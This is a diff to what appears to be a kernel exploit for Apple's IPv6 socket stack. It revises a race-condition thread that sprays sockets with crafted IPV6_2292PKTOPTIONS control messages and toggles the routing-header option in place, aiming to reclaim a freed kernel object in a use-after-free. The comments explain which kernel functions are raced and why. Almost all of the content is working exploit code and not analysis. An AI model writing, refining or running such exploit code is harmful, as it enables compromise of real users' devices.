@@ -913,15 +913,20 @@ static atomic_uint_fast64_t g_c2_ns;
  * the receiver tell which pool socket's opt reclaimed the victim slot. */
 #define SND_SPRAY_TC_BASE 100
 static uint8_t g_spray6_ctl[256];
+static uint8_t g_spray6_ctl_north[256]; /* same TCLASS+PKTINFO cmsgs, NO RTHDR */
 static uint8_t g_spray6_tc_off;
 static socklen_t g_spray6_ctl_len;
+static socklen_t g_spray6_ctl_north_len;
 static atomic_int g_spray6_ok;
 static uint8_t g_flip_rth[24];
 /* RTHDR flip race: closer sets g_flip_req=seq right after the pool spray; the
- * flipper thread toggles IPV6_RTHDR (clear len=0 -> set len=24) on the pool
- * socket(s) until main sets g_flip_stop=seq at the end of the round. Goal:
- * provider reads rthdr==NULL at MAKE_EXTHDR (no exthdrs, no EINVAL drop) and
- * rthdr!=NULL at the route check (ro=&opt->ip6po_route, embedded route). */
+ * flipper thread toggles the pool opt's ip6po_rthdr NULL<->non-NULL until main
+ * sets g_flip_stop=seq at the end of the round. Toggling goes through
+ * IPV6_2292PKTOPTIONS with/without an RTHDR cmsg (ip6_pcbopts reuses the same
+ * ip6_pktopts allocation in place; setsockopt(IPV6_RTHDR,NULL,0) fails with
+ * EMSGSIZE because soopt_getm rejects valsize<=0). Goal: provider reads
+ * rthdr==NULL at MAKE_EXTHDR (no exthdrs, no EINVAL drop) and rthdr!=NULL at
+ * the route check (ro=&opt->ip6po_route, embedded route + ROUTE_RELEASE race). */
 static atomic_int g_flip_req;
 static atomic_int g_flip_stop;
 static atomic_int g_flip_quiesce;
@@ -958,6 +963,10 @@ static int snd_build_spray6_ctl(void) {
     cm->cmsg_type = IPV6_PKTINFO;
     memcpy(CMSG_DATA(cm), &pi, sizeof pi);
     o += CMSG_SPACE(sizeof(struct in6_pktinfo));
+    /* North variant: TCLASS + PKTINFO only; no RTHDR -> ip6_initpktopts()
+     * zeroes ip6po_rthdr and ip6_clearpktopts() ROUTE_RELEASEs ip6po_route. */
+    memcpy(g_spray6_ctl_north, g_spray6_ctl, o);
+    g_spray6_ctl_north_len = (socklen_t)o;
     cm = (struct cmsghdr *)(void *)(g_spray6_ctl + o);
     cm->cmsg_len = CMSG_LEN(24);
     cm->cmsg_level = IPPROTO_IPV6;
@@ -986,19 +995,38 @@ static void *snd_flipper_thread(void *arg) {
         }
         seen = req;
         int pass = 0;
+        int *tcn = (int *)(void *)(g_spray6_ctl_north + g_spray6_tc_off);
+        int *tcr = (int *)(void *)(g_spray6_ctl + g_spray6_tc_off);
         while (atomic_load_explicit(&g_flip_stop, memory_order_acquire) != req) {
             int n = atomic_load_explicit(&g_pool_n, memory_order_relaxed);
             if (n > SND_POOL_N) n = SND_POOL_N;
             int winner = atomic_load_explicit(&g_flip_winner_fd, memory_order_relaxed);
             if (winner >= 0 && winner < n && (pass & 3) != 3) {
-                /* 3 of 4 passes: tight clear/set toggle on the pool fd whose
-                 * TCLASS was observed in a delivered record1 (fast cycle). */
+                /* 3 of 4 passes: tight in-place clear/set toggle on the pool fd
+                 * whose TCLASS was observed in a delivered record1. Clearing
+                 * goes through IPV6_2292PKTOPTIONS with a ctl buffer WITHOUT
+                 * the RTHDR cmsg: ip6_pcbopts() reuses the same ip6_pktopts
+                 * allocation, clears rthdr (NULL) and ROUTE_RELEASEs the
+                 * embedded route; the following call with RTHDR re-sets it. */
                 int fd = g_pool_fds[winner];
                 if (fd >= 0) {
-                    for (int k = 0; k < 4; k++) {
-                        (void)setsockopt(fd, IPPROTO_IPV6, SND_IPV6_RTHDR, NULL, 0);
-                        (void)setsockopt(fd, IPPROTO_IPV6, SND_IPV6_RTHDR,
-                                         g_flip_rth, (socklen_t)sizeof g_flip_rth);
+                    int tcv = SND_SPRAY_TC_BASE + winner;
+                    *tcn = tcv;
+                    *tcr = tcv;
+                    for (int k = 0; k < 3; k++) {
+                        errno = 0;
+                        int r0 = setsockopt(fd, IPPROTO_IPV6, SND_IPV6_2292PKTOPTIONS,
+                                            g_spray6_ctl_north, g_spray6_ctl_north_len);
+                        int e0 = (r0 == 0) ? 0 : errno;
+                        errno = 0;
+                        int r1 = setsockopt(fd, IPPROTO_IPV6, SND_IPV6_2292PKTOPTIONS,
+                                            g_spray6_ctl, g_spray6_ctl_len);
+                        int e1 = (r1 == 0) ? 0 : errno;
+                        if (!flip_logged_once) {
+                            flip_logged_once = 1;
+                            [[ProbeLog shared] log:@"snduafR6: flipper focus fd=%d north_ret=%d errno=%d rth_ret=%d errno=%d",
+                                winner, r0, e0, r1, e1];
+                        }
                         if (atomic_load_explicit(&g_flip_stop, memory_order_acquire) == req) break;
                     }
                 }
@@ -1009,23 +1037,26 @@ static void *snd_flipper_thread(void *arg) {
                 for (int i = 0; i < n; i++) {
                     int fd = g_pool_fds[i];
                     if (fd >= 0) {
+                        *tcn = SND_SPRAY_TC_BASE + i;
                         errno = 0;
-                        int r = setsockopt(fd, IPPROTO_IPV6, SND_IPV6_RTHDR, NULL, 0);
+                        int r = setsockopt(fd, IPPROTO_IPV6, SND_IPV6_2292PKTOPTIONS,
+                                           g_spray6_ctl_north, g_spray6_ctl_north_len);
                         if (i == 0) { rc0 = r; re0 = (r == 0) ? 0 : errno; }
                     }
                 }
                 for (int i = 0; i < n; i++) {
                     int fd = g_pool_fds[i];
                     if (fd >= 0) {
+                        *tcr = SND_SPRAY_TC_BASE + i;
                         errno = 0;
-                        int r = setsockopt(fd, IPPROTO_IPV6, SND_IPV6_RTHDR,
-                                           g_flip_rth, (socklen_t)sizeof g_flip_rth);
+                        int r = setsockopt(fd, IPPROTO_IPV6, SND_IPV6_2292PKTOPTIONS,
+                                           g_spray6_ctl, g_spray6_ctl_len);
                         if (i == 0) { rs0 = r; se0 = (r == 0) ? 0 : errno; }
                     }
                 }
                 if (!flip_logged_once) {
                     flip_logged_once = 1;
-                    [[ProbeLog shared] log:@"snduafR6: flipper fd0 clear_ret=%d errno=%d set_ret=%d errno=%d n=%d",
+                    [[ProbeLog shared] log:@"snduafR6: flipper sweep fd0 north_ret=%d errno=%d rth_ret=%d errno=%d n=%d",
                         rc0, re0, rs0, se0, n];
                 }
             }
@@ -2594,7 +2625,7 @@ void ProbeSndReclaim6(void) {
     }
     pthread_t fth;
     int fth_ok = (pthread_create(&fth, NULL, snd_flipper_thread, NULL) == 0);
-    [[ProbeLog shared] log:@"snduafR6: flipper thread %s (clear/set IPV6_RTHDR on pool fds; focus fd once HITPOOL seen)", fth_ok ? "OK" : "FAIL"];
+    [[ProbeLog shared] log:@"snduafR6: flipper thread %s (PKTOPTIONS north<->rthdr toggle on pool fds; focus fd once HITPOOL seen)", fth_ok ? "OK" : "FAIL"];
 
     uint64_t lo_us = 0, hi_us = 2000;
     if (flip_n) {
